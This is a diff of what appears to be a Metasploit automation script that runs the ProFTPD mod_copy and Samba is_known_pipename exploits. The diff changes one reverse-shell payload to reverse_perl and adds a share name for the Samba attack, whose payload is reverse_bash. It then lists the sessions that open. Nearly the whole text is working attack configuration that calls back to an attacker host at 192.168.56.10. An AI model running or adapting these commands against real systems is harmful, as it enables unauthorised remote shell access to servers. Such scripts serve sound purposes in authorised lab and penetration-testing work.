@@ -15,7 +15,7 @@ use exploit/unix/ftp/proftpd_modcopy_exec
 set RPORT 21
 set SITEPATH /var/www/html
 set TARGETURI /
-set PAYLOAD php/meterpreter/reverse_tcp
+set PAYLOAD cmd/unix/reverse_perl
 run
 sleep 25
 sessions -l
@@ -158,6 +158,7 @@ setg LHOST 192.168.56.10
 setg LPORT 4453
 use exploit/linux/samba/is_known_pipename
 set RPORT 445
+set SMB_SHARE_NAME public
 set PAYLOAD cmd/unix/reverse_bash
 run
 sleep 30
